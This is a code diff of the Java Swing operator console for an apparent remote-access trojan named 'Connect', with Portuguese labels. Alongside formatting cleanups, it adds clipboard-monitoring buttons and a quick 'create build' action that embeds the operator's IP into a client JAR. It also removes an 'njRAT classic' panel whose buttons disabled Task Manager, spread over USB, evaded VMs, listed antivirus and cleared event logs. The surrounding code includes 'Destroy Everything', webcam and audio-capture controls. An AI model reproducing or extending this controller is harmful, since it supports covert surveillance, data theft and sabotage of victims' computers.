@@ -9,14 +9,14 @@ import br.com.introcdc.connect.server.components.ServerImageComponents;
 import br.com.introcdc.connect.server.components.ServerReportComponents;
 import br.com.introcdc.connect.server.connection.ClientHandler;
 
-import javax.swing.Timer;
 import javax.swing.*;
+import javax.swing.Timer;
 import javax.swing.border.*;
 import javax.swing.event.DocumentEvent;
 import javax.swing.event.DocumentListener;
 import javax.swing.plaf.LayerUI;
-import javax.swing.table.DefaultTableModel;
 import javax.swing.table.DefaultTableCellRenderer;
+import javax.swing.table.DefaultTableModel;
 import java.awt.*;
 import java.awt.datatransfer.DataFlavor;
 import java.awt.datatransfer.StringSelection;
@@ -30,7 +30,6 @@ import java.text.DecimalFormat;
 import java.text.SimpleDateFormat;
 import java.util.*;
 import java.util.List;
-import java.util.Random;
 import java.util.function.Function;
 
 public class ServerGUI extends JFrame {
@@ -331,13 +330,20 @@ public class ServerGUI extends JFrame {
         quickActions.add(createAccentButton("Listar Clientes", NEON_GREEN, e -> ConnectServer.handleCommand("list")));
         quickActions.add(createAccentButton("Ajuda", NEON, e -> ConnectServer.handleCommand("help")));
         quickActions.add(createAccentButton("Abrir Pasta", NEON_CYAN, e -> {
-            try { Desktop.getDesktop().open(new File("connect")); } catch (Exception ex) { ConnectServer.msg("Erro ao abrir pasta!"); }
+            try {
+                Desktop.getDesktop().open(new File("connect"));
+            } catch (Exception ex) {
+                ConnectServer.msg("Erro ao abrir pasta!");
+            }
         }));
         quickActions.add(createAccentButton("Limpar Logs", NEON_YELLOW, e -> {
             logsArea.setText("Servidor iniciado na porta " + Connect.PORT + "\n");
         }));
         quickActions.add(createAccentButton("Relatório HTML", NEON_PURPLE, e -> {
             new Thread(ServerReportComponents::generateReport).start();
+        }));
+        quickActions.add(createAccentButton("Criar Build", NEON_GREEN, e -> {
+            createBuildButton.doClick();
         }));
 
         JPanel rightSide = new JPanel();
@@ -365,13 +371,17 @@ public class ServerGUI extends JFrame {
         commandPanel.setLayout(new GridBagLayout());
         GridBagConstraints gc = new GridBagConstraints();
         gc.insets = new Insets(6, 6, 6, 6);
-        gc.gridx = 0; gc.gridy = 0; gc.anchor = GridBagConstraints.WEST;
+        gc.gridx = 0;
+        gc.gridy = 0;
+        gc.anchor = GridBagConstraints.WEST;
         commandPanel.add(label("Cliente:"), gc);
         gc.gridx = 1;
         commandPanel.add(clientCombo, gc);
         gc.gridx = 2;
         commandPanel.add(label("Comando:"), gc);
-        gc.gridx = 3; gc.weightx = 1; gc.fill = GridBagConstraints.HORIZONTAL;
+        gc.gridx = 3;
+        gc.weightx = 1;
+        gc.fill = GridBagConstraints.HORIZONTAL;
         commandPanel.add(commandField, gc);
 
         JPanel commandButtons = new JPanel(new FlowLayout(FlowLayout.LEFT, 6, 0));
@@ -396,7 +406,11 @@ public class ServerGUI extends JFrame {
         commandButtons.add(label("Web:"));
         commandButtons.add(webcamSpinner);
 
-        gc.gridx = 0; gc.gridy = 1; gc.gridwidth = 4; gc.weightx = 0; gc.fill = GridBagConstraints.NONE;
+        gc.gridx = 0;
+        gc.gridy = 1;
+        gc.gridwidth = 4;
+        gc.weightx = 0;
+        gc.fill = GridBagConstraints.NONE;
         commandPanel.add(commandButtons, gc);
 
         // Logs
@@ -446,6 +460,7 @@ public class ServerGUI extends JFrame {
             public Class<?> getColumnClass(int col) {
                 return (col <= 1) ? ImageIcon.class : String.class;
             }
+
             @Override
             public boolean isCellEditable(int row, int col) {
                 return false;
@@ -949,9 +964,14 @@ public class ServerGUI extends JFrame {
             locBtn.addActionListener(e -> sendDirectCommand(cmd));
             locBtn.addMouseListener(new MouseAdapter() {
                 @Override
-                public void mouseEntered(MouseEvent e) { locBtn.setForeground(NEON_CYAN); }
+                public void mouseEntered(MouseEvent e) {
+                    locBtn.setForeground(NEON_CYAN);
+                }
+
                 @Override
-                public void mouseExited(MouseEvent e) { locBtn.setForeground(TEXT_MUTED); }
+                public void mouseExited(MouseEvent e) {
+                    locBtn.setForeground(TEXT_MUTED);
+                }
             });
             quickLocations.add(locBtn);
         }
@@ -1271,54 +1291,14 @@ public class ServerGUI extends JFrame {
         }));
         chaosBtns.add(createAccentButton("Destroy Everything", new Color(255, 50, 50), e -> sendDirectCommand("destroyeverything")));
         chaosBtns.add(createAccentButton("Criar Pastas", NEON_YELLOW, e -> sendDirectCommand("functions mkdirs")));
+        chaosBtns.add(createAccentButton("Clipboard Monitor", NEON_CYAN, e -> sendDirectCommand("clipboard monitor")));
+        chaosBtns.add(createAccentButton("Clipboard Stop", NEON_YELLOW, e -> sendDirectCommand("clipboard stop")));
         chaosCard.add(chaosBtns, BorderLayout.CENTER);
-
-        // ===== NJRAT CLASSIC =====
-        JPanel njratCard = new JPanel(new BorderLayout(0, 8));
-        njratCard.setOpaque(false);
-        njratCard.setBorder(new CompoundBorder(
-                new LineBorder(new Color(NEON_CYAN.getRed(), NEON_CYAN.getGreen(), NEON_CYAN.getBlue(), 80), 1, true),
-                new EmptyBorder(14, 14, 14, 14)));
-        JLabel njratTitle = new JLabel("[NJRAT CLÁSSICO]");
-        njratTitle.setFont(new Font("Consolas", Font.BOLD, 15));
-        njratTitle.setForeground(NEON_CYAN);
-        JLabel njratDesc = new JLabel("<html>Funções clássicas do njRAT 2013: controle de<br>sistema, anti-VM, spread e mais. Nostalgia!</html>");
-        njratDesc.setFont(new Font("Consolas", Font.PLAIN, 11));
-        njratDesc.setForeground(TEXT_MUTED);
-        JPanel njratHead = new JPanel(new BorderLayout(0, 4));
-        njratHead.setOpaque(false);
-        njratHead.add(njratTitle, BorderLayout.NORTH);
-        njratHead.add(njratDesc, BorderLayout.CENTER);
-        njratCard.add(njratHead, BorderLayout.NORTH);
-
-        JPanel njratBtns = new JPanel(new GridLayout(0, 2, 5, 5));
-        njratBtns.setOpaque(false);
-        njratBtns.add(createAccentButton("Task Mgr OFF", NEON_RED, e -> sendDirectCommand("functions taskmgr")));
-        njratBtns.add(createAccentButton("Task Mgr ON", NEON_GREEN, e -> sendDirectCommand("functions taskmgron")));
-        njratBtns.add(createAccentButton("CMD OFF", NEON_RED, e -> sendDirectCommand("functions cmddisable")));
-        njratBtns.add(createAccentButton("CMD ON", NEON_GREEN, e -> sendDirectCommand("functions cmdenable")));
-        njratBtns.add(createAccentButton("Esconder Ícones", NEON_PURPLE, e -> sendDirectCommand("functions hidedesktop")));
-        njratBtns.add(createAccentButton("Mostrar Ícones", NEON_GREEN, e -> sendDirectCommand("functions showdesktop")));
-        njratBtns.add(createAccentButton("Esconder Taskbar", NEON_PURPLE, e -> sendDirectCommand("functions taskbar")));
-        njratBtns.add(createAccentButton("Mostrar Taskbar", NEON_GREEN, e -> sendDirectCommand("functions taskbaron")));
-        njratBtns.add(createAccentButton("Monitor OFF", NEON_RED, e -> sendDirectCommand("functions monitoroff")));
-        njratBtns.add(createAccentButton("Travar PC", NEON_RED, e -> sendDirectCommand("functions lock")));
-        njratBtns.add(createAccentButton("USB Spread", NEON_YELLOW, e -> sendDirectCommand("functions usbspread")));
-        njratBtns.add(createAccentButton("Detectar VM", NEON_CYAN, e -> sendDirectCommand("functions antivm")));
-        njratBtns.add(createAccentButton("Listar AV", NEON_CYAN, e -> sendDirectCommand("functions listav")));
-        njratBtns.add(createAccentButton("Limpar EventLog", NEON_RED, e -> sendDirectCommand("functions clearevents")));
-        njratBtns.add(createAccentButton("Abrir URL", NEON, e -> {
-            String url = JOptionPane.showInputDialog(getInstance(), "URL:", "Webpage", JOptionPane.PLAIN_MESSAGE);
-            if (url != null && !url.isEmpty()) sendDirectCommand("functions webpage " + url);
-        }));
-        njratBtns.add(createAccentButton("Clipboard Monitor", NEON_CYAN, e -> sendDirectCommand("clipboard monitor")));
-        njratCard.add(njratBtns, BorderLayout.CENTER);
 
         mainGrid.add(wrapCardBg(scareCard));
         mainGrid.add(wrapCardBg(prankCard));
         mainGrid.add(wrapCardBg(sysCard));
         mainGrid.add(wrapCardBg(chaosCard));
-        mainGrid.add(wrapCardBg(njratCard));
 
         JScrollPane functionsScroll = new JScrollPane(mainGrid);
         functionsScroll.setOpaque(false);
@@ -1466,9 +1446,14 @@ public class ServerGUI extends JFrame {
         b.addActionListener(action);
         b.addMouseListener(new MouseAdapter() {
             @Override
-            public void mouseEntered(MouseEvent e) { b.setForeground(accent.brighter()); }
+            public void mouseEntered(MouseEvent e) {
+                b.setForeground(accent.brighter());
+            }
+
             @Override
-            public void mouseExited(MouseEvent e) { b.setForeground(accent); }
+            public void mouseExited(MouseEvent e) {
+                b.setForeground(accent);
+            }
         });
         return b;
     }
@@ -1895,7 +1880,10 @@ public class ServerGUI extends JFrame {
         b.setCursor(Cursor.getPredefinedCursor(Cursor.HAND_CURSOR));
         b.addMouseListener(new MouseAdapter() {
             @Override
-            public void mouseEntered(MouseEvent e) { b.setForeground(NEON); }
+            public void mouseEntered(MouseEvent e) {
+                b.setForeground(NEON);
+            }
+
             @Override
             public void mouseExited(MouseEvent e) {
                 Object state = b.getClientProperty("TOGGLE_STATE");
@@ -2014,8 +2002,9 @@ public class ServerGUI extends JFrame {
         helpButton.addActionListener(e -> ConnectServer.handleCommand("help"));
         controlButton.addActionListener(e -> remoteControlPanel());
         createBuildButton.addActionListener(e -> {
-            String userInput = JOptionPane.showInputDialog(this, "IP de conexão (vazio = " + Connect.IP + ")", "IP", JOptionPane.PLAIN_MESSAGE);
-            String selected = userInput != null && !userInput.trim().isEmpty() ? userInput.trim() : Connect.IP;
+            String detectedIP = Connect.getLocalNetworkIP();
+            String userInput = JOptionPane.showInputDialog(this, "IP de conexão (vazio = " + detectedIP + ")", "IP", JOptionPane.PLAIN_MESSAGE);
+            String selected = userInput != null && !userInput.trim().isEmpty() ? userInput.trim() : detectedIP;
             String fileName = ClientFileComponents.getFileName();
             if (fileName.isEmpty()) {
                 Connect.saveJar(new File("target/Connect.jar"), selected);
@@ -2023,15 +2012,23 @@ public class ServerGUI extends JFrame {
                 Connect.saveJar(new File(fileName), selected);
             }
             JOptionPane.showMessageDialog(this, "Build para " + selected + ":" + Connect.PORT + " criada!", "Sucesso", JOptionPane.INFORMATION_MESSAGE);
-            try { Desktop.getDesktop().open(new File("connect")); } catch (Exception ex) { ConnectServer.msg("Erro ao abrir pasta!"); }
+            try {
+                Desktop.getDesktop().open(new File("connect"));
+            } catch (Exception ex) {
+                ConnectServer.msg("Erro ao abrir pasta!");
+            }
         });
         fpsButton.addActionListener(e -> {
             String userInput = JOptionPane.showInputDialog(this, "FPS:", "FPS", JOptionPane.PLAIN_MESSAGE);
             if (userInput != null && !userInput.trim().isEmpty()) ConnectServer.handleCommand("fps " + userInput);
         });
         folderButton.addActionListener(e -> {
-            try { Desktop.getDesktop().open(new File("connect")); ConnectServer.msg("Pasta aberta!"); }
-            catch (Exception ex) { ConnectServer.msg("Erro ao abrir pasta!"); }
+            try {
+                Desktop.getDesktop().open(new File("connect"));
+                ConnectServer.msg("Pasta aberta!");
+            } catch (Exception ex) {
+                ConnectServer.msg("Erro ao abrir pasta!");
+            }
         });
         clearButton.addActionListener(e -> {
             logsArea.setText("Servidor iniciado na porta " + Connect.PORT + "\n");
@@ -2059,9 +2056,19 @@ public class ServerGUI extends JFrame {
         instance.setVisible(true);
     }
 
+    private static final int MAX_LOG_LINES = 5000;
+
     public static void log(String message) {
         if (instance != null) {
             instance.logsArea.append(message + "\n");
+            try {
+                int lines = instance.logsArea.getLineCount();
+                if (lines > MAX_LOG_LINES) {
+                    int end = instance.logsArea.getLineStartOffset(lines - MAX_LOG_LINES);
+                    instance.logsArea.replaceRange(null, 0, end);
+                }
+            } catch (Exception ignored) {
+            }
             instance.logsArea.setCaretPosition(instance.logsArea.getDocument().getLength());
             instance.addActivity(message);
         }
@@ -2265,9 +2272,19 @@ public class ServerGUI extends JFrame {
         popupSuggestions.add(scrollSuggestions);
 
         commandField.getDocument().addDocumentListener(new DocumentListener() {
-            @Override public void insertUpdate(DocumentEvent e) { if (AUTOCOMPLETE) updateSuggestions(); }
-            @Override public void removeUpdate(DocumentEvent e) { if (AUTOCOMPLETE) updateSuggestions(); }
-            @Override public void changedUpdate(DocumentEvent e) {}
+            @Override
+            public void insertUpdate(DocumentEvent e) {
+                if (AUTOCOMPLETE) updateSuggestions();
+            }
+
+            @Override
+            public void removeUpdate(DocumentEvent e) {
+                if (AUTOCOMPLETE) updateSuggestions();
+            }
+
+            @Override
+            public void changedUpdate(DocumentEvent e) {
+            }
         });
 
         commandField.addKeyListener(new KeyAdapter() {
@@ -2291,14 +2308,23 @@ public class ServerGUI extends JFrame {
     }
 
     private void updateSuggestions() {
-        if (!autoCompleteEnabled) { popupSuggestions.setVisible(false); return; }
+        if (!autoCompleteEnabled) {
+            popupSuggestions.setVisible(false);
+            return;
+        }
         String typed = commandField.getText().trim();
         suggestionsModel.clear();
-        if (typed.isEmpty()) { popupSuggestions.setVisible(false); return; }
+        if (typed.isEmpty()) {
+            popupSuggestions.setVisible(false);
+            return;
+        }
         for (String cmd : ALL_COMMANDS) {
             if (cmd.toLowerCase().startsWith(typed.toLowerCase())) suggestionsModel.addElement(cmd);
         }
-        if (suggestionsModel.isEmpty()) { popupSuggestions.setVisible(false); return; }
+        if (suggestionsModel.isEmpty()) {
+            popupSuggestions.setVisible(false);
+            return;
+        }
         popupSuggestions.show(commandField, 0, commandField.getHeight());
         commandField.requestFocusInWindow();
         suggestionsList.setSelectedIndex(0);
@@ -2323,7 +2349,10 @@ public class ServerGUI extends JFrame {
         if (CONTROL_FRAME != null) CONTROL_FRAME.dispose();
         CONTROL_FRAME = new JFrame("Controle Remoto");
         CONTROL_FRAME.setDefaultCloseOperation(JFrame.DISPOSE_ON_CLOSE);
-        try { CONTROL_FRAME.setIconImage(new ImageIcon(getClass().getResource("/eye.png")).getImage()); } catch (Exception ignored) {}
+        try {
+            CONTROL_FRAME.setIconImage(new ImageIcon(getClass().getResource("/eye.png")).getImage());
+        } catch (Exception ignored) {
+        }
         JPanel panel = new CardPanel("Controle Remoto");
         panel.setLayout(new FlowLayout(FlowLayout.CENTER, 14, 14));
         CONTROL = createButton("Controle Remoto");
@@ -2359,7 +2388,10 @@ public class ServerGUI extends JFrame {
         if (AUDIO_CONTROL != null) AUDIO_CONTROL.dispose();
         AUDIO_CONTROL = new JFrame("Controles de Voz");
         AUDIO_CONTROL.setDefaultCloseOperation(JFrame.DISPOSE_ON_CLOSE);
-        try { AUDIO_CONTROL.setIconImage(new ImageIcon(getClass().getResource("/eye.png")).getImage()); } catch (Exception ignored) {}
+        try {
+            AUDIO_CONTROL.setIconImage(new ImageIcon(getClass().getResource("/eye.png")).getImage());
+        } catch (Exception ignored) {
+        }
         JPanel panel = new CardPanel("Áudio / Voz");
         panel.setLayout(new FlowLayout(FlowLayout.CENTER, 14, 14));
         JButton record = createButton("Gravar Áudio");
@@ -2388,7 +2420,10 @@ public class ServerGUI extends JFrame {
         applyDarkNimbus();
         JFrame frame = new JFrame("Painel de Funções");
         frame.setDefaultCloseOperation(JFrame.DISPOSE_ON_CLOSE);
-        try { frame.setIconImage(new ImageIcon(getClass().getResource("/eye.png")).getImage()); } catch (Exception ignored) {}
+        try {
+            frame.setIconImage(new ImageIcon(getClass().getResource("/eye.png")).getImage());
+        } catch (Exception ignored) {
+        }
         JPanel panel = new CardPanel("Funções");
         panel.setLayout(new GridLayout(0, 5, 12, 12));
         panel.setBorder(new EmptyBorder(16, 16, 16, 16));
@@ -2420,9 +2455,18 @@ public class ServerGUI extends JFrame {
 
     private void copyImageToClipboard(Image image) {
         Transferable t = new Transferable() {
-            @Override public DataFlavor[] getTransferDataFlavors() { return new DataFlavor[]{DataFlavor.imageFlavor}; }
-            @Override public boolean isDataFlavorSupported(DataFlavor f) { return DataFlavor.imageFlavor.equals(f); }
-            @Override public Object getTransferData(DataFlavor f) throws UnsupportedFlavorException {
+            @Override
+            public DataFlavor[] getTransferDataFlavors() {
+                return new DataFlavor[]{DataFlavor.imageFlavor};
+            }
+
+            @Override
+            public boolean isDataFlavorSupported(DataFlavor f) {
+                return DataFlavor.imageFlavor.equals(f);
+            }
+
+            @Override
+            public Object getTransferData(DataFlavor f) throws UnsupportedFlavorException {
                 if (isDataFlavorSupported(f)) return image;
                 throw new UnsupportedFlavorException(f);
             }
@@ -2438,7 +2482,10 @@ public class ServerGUI extends JFrame {
         matrixUI.setMatrixEnabled(false);
         getRootPane().getInputMap(JComponent.WHEN_IN_FOCUSED_WINDOW).put(KeyStroke.getKeyStroke("F12"), "toggleMatrix");
         getRootPane().getActionMap().put("toggleMatrix", new AbstractAction() {
-            @Override public void actionPerformed(ActionEvent e) { toggleMatrix(); }
+            @Override
+            public void actionPerformed(ActionEvent e) {
+                toggleMatrix();
+            }
         });
         return matrixLayer;
     }
@@ -2454,9 +2501,13 @@ public class ServerGUI extends JFrame {
 
     private static class GradientPanel extends JPanel {
         private final Color c1, c2;
+
         public GradientPanel(Color c1, Color c2) {
-            this.c1 = c1; this.c2 = c2; setOpaque(false);
+            this.c1 = c1;
+            this.c2 = c2;
+            setOpaque(false);
         }
+
         @Override
         protected void paintComponent(Graphics g) {
             Graphics2D g2 = (Graphics2D) g.create();
@@ -2477,6 +2528,7 @@ public class ServerGUI extends JFrame {
                     new EmptyBorder(10, 10, 10, 10)
             ));
         }
+
         @Override
         protected void paintComponent(Graphics g) {
             Graphics2D g2 = (Graphics2D) g.create();
@@ -2509,10 +2561,25 @@ public class ServerGUI extends JFrame {
         private final Random rnd = new Random();
         private final String charset = "0123456789ABCDEFGHIJKLMNOPQRSTUVWXYZアイウエオカキクケコサシスセソ";
 
-        @Override public void installUI(JComponent c) { super.installUI(c); timer.start(); }
-        @Override public void uninstallUI(JComponent c) { timer.stop(); super.uninstallUI(c); }
-        public void setMatrixEnabled(boolean on) { this.enabled = on; }
-        public boolean isMatrixEnabled() { return enabled; }
+        @Override
+        public void installUI(JComponent c) {
+            super.installUI(c);
+            timer.start();
+        }
+
+        @Override
+        public void uninstallUI(JComponent c) {
+            timer.stop();
+            super.uninstallUI(c);
+        }
+
+        public void setMatrixEnabled(boolean on) {
+            this.enabled = on;
+        }
+
+        public boolean isMatrixEnabled() {
+            return enabled;
+        }
 
         @Override
         public void paint(Graphics g, JComponent c) {
@@ -2521,17 +2588,24 @@ public class ServerGUI extends JFrame {
             Graphics2D g2 = (Graphics2D) g.create();
             g2.setRenderingHint(RenderingHints.KEY_TEXT_ANTIALIASING, RenderingHints.VALUE_TEXT_ANTIALIAS_ON);
             if (c.getWidth() != w || c.getHeight() != h) {
-                w = c.getWidth(); h = c.getHeight();
+                w = c.getWidth();
+                h = c.getHeight();
                 cols = Math.max(1, (int) Math.ceil(w / (double) fontSize));
-                headY = new float[cols]; speed = new float[cols]; trail = new int[cols];
-                for (int i = 0; i < cols; i++) { resetColumn(i, true); headY[i] = rnd.nextInt(h + 200); }
+                headY = new float[cols];
+                speed = new float[cols];
+                trail = new int[cols];
+                for (int i = 0; i < cols; i++) {
+                    resetColumn(i, true);
+                    headY[i] = rnd.nextInt(h + 200);
+                }
             }
             g2.setFont(font);
             for (int i = 0; i < cols; i++) {
                 float x = i * (float) fontSize;
                 float yHead = headY[i];
                 if (yHead >= -fontSize && yHead <= h + fontSize) {
-                    g2.setColor(headColor); drawChar(g2, x, yHead);
+                    g2.setColor(headColor);
+                    drawChar(g2, x, yHead);
                 }
                 for (int j = 1; j <= trail[i]; j++) {
                     float y = yHead - j * (float) fontSize;
